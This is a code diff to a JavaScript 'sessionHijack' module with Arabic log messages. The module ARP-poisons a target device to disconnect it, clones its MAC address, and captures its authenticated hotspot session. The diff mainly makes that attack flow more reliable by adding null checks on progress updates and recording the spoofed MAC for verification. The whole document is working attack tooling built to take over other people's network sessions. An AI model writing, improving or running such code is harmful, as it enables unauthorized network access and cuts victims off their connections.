@@ -467,6 +467,7 @@ const sessionHijack = {
     const hijackId = Date.now().toString(36);
     let originalMac = null;
     let macSpoofed = false;
+    let spoofedNewMac = null;
     let startTime = Date.now();
 
     hijackProgress = {
@@ -602,7 +603,7 @@ const sessionHijack = {
         try { originalMac = await wifiManager.getCurrentMac(); } catch {}
       }
       if (!originalMac) originalMac = 'غير معروف';
-      hijackProgress.progress = 10;
+      if (hijackProgress) hijackProgress.progress = 10;
       emitStep('save_original_mac', 'done', originalMac);
       emitLog(`💾 حفظ MAC الأصلي: ${originalMac}`);
 
@@ -629,7 +630,7 @@ const sessionHijack = {
         const poisonSec = options.disconnectDuration || 10;
         emitLog(`☠️ تسميم ARP للهدف ${targetIp} لمدة ${poisonSec} ثوانٍ`);
         await arpSpoofer.poisonAndWait(targetIp, targetMac, poisonSec * 1000);
-        hijackProgress.progress = 20;
+        if (hijackProgress) hijackProgress.progress = 20;
         emitStep('arp_poison', 'done');
         emitLog(`✅ تم فصل الهدف ${targetIp}`);
       }
@@ -648,6 +649,7 @@ const sessionHijack = {
           emitLog(`✅ MAC مطابق مسبقاً — تخطي التغيير`);
           macSpoofed = true;
           skipSpoof = true;
+          spoofedNewMac = targetMac;
         }
       } catch {}
 
@@ -657,8 +659,9 @@ const sessionHijack = {
           emitLog(`ℹ️ MAC الهدف UAA (LAA=0) — سيُطبَّق حرفياً بدون تعديل LAA bit`, 'warn');
         }
         try {
-          await wifiManager.spoofMac(targetMac, { noLaaFix: true, adapterName: adapterTag.adapter || undefined });
+          const spoofResult = await wifiManager.spoofMac(targetMac, { noLaaFix: true, adapterName: adapterTag.adapter || undefined, skipWait: true });
           macSpoofed = true;
+          spoofedNewMac = (spoofResult && spoofResult.newMac) ? spoofResult.newMac : null;
         } catch (spoofErr) {
           adapterStore.recordSpoofAttempt(targetMac, false, spoofErr.message, adapterTag.adapter);
           emitLog(`❌ فشل تغيير MAC: ${spoofErr.message}`, 'error');
@@ -667,12 +670,13 @@ const sessionHijack = {
         }
       }
 
-      hijackProgress.progress = 45;
+      if (hijackProgress) hijackProgress.progress = 45;
 
-      // التحقق الحرفي 100% — لا تُقبل عناوين مقاربة
+      // التحقق الحرفي 100% — لا تُقبل عناوين مقاربة (باستخدام newMac من نتيجة spoof إن وُجد، وإلا getCurrentMac)
       const verifyMac = async () => {
         try {
-          const cur = await wifiManager.getCurrentMac();
+          let cur = spoofedNewMac;
+          if (!cur) cur = await wifiManager.getCurrentMac();
           return normalizeMac(cur) === targetClean;
         } catch { return false; }
       };
@@ -685,7 +689,7 @@ const sessionHijack = {
       }
 
       adapterStore.recordSpoofAttempt(targetMac, true, null, adapterTag.adapter);
-      hijackProgress.progress = 60;
+      if (hijackProgress) hijackProgress.progress = 60;
       emitStep('spoof_mac', 'done', targetMac);
       emitLog(`✅ MAC مطابق 100%: ${originalMac} ← ${targetMac}`, 'success');
 
@@ -739,7 +743,7 @@ const sessionHijack = {
         await sleep(500);
       }
 
-      hijackProgress.progress = 55;
+      if (hijackProgress) hijackProgress.progress = 55;
       emitStep('wait_for_connection', 'done');
       emitLog(`✅ تم الاتصال بالشبكة`);
 
@@ -772,11 +776,11 @@ const sessionHijack = {
         if (strategy === 'session-capture') {
           emitLog(`✅ MAC متطابق — متابعة لاقتناص الـ lastuser`, 'success');
           emitStep('verify_mac_ip', 'done', { mac: macOk, ip: ipOk });
-          hijackProgress.progress = 65;
+          if (hijackProgress) hijackProgress.progress = 65;
         } else {
           emitLog(`✅✅✅ اختراق ناجح! MAC=${targetMac}${options.forceIp ? ' IP=' + options.forceIp : ''}`, 'success');
           emitStep('verify_mac_ip', 'done', { mac: macOk, ip: ipOk });
-          hijackProgress.progress = 90;
+          if (hijackProgress) hijackProgress.progress = 90;
           try {
             const { quickCheck } = require('./wifi-manager');
             const q = await quickCheck();
@@ -821,13 +825,13 @@ const sessionHijack = {
       if (detectedHotspot.sessionActive) {
         emitLog(`✅ الجلسة نشطة! تم اكتشاف جلسة موجودة مسبقاً`, 'success');
         emitStep('detect_hotspot', 'done', detectedHotspot);
-        hijackProgress.progress = 90;
+        if (hijackProgress) hijackProgress.progress = 90;
         emitStep('verify_session', 'done', { sessionActive: true });
         return complete(true, { sessionActive: true }, null, 'session-found');
       }
 
       emitStep('detect_hotspot', 'done', detectedHotspot);
-      hijackProgress.progress = 65;
+      if (hijackProgress) hijackProgress.progress = 65;
 
       emitStep('verify_session', 'running');
       emitLog(`🔍 تشغيل الاستراتيجية: ${STRATEGY_LABELS[strategy]?.label || strategy}`);
@@ -857,7 +861,7 @@ const sessionHijack = {
         finalResult = await trySessionCapture(gatewayIp, currentSsid, targetMac, targetIp);
       }
 
-      hijackProgress.progress = 90;
+      if (hijackProgress) hijackProgress.progress = 90;
       emitStep('verify_session', 'done', finalResult.sessionInfo);
 
       const effectiveStrategy = finalResult.strategy || strategy;
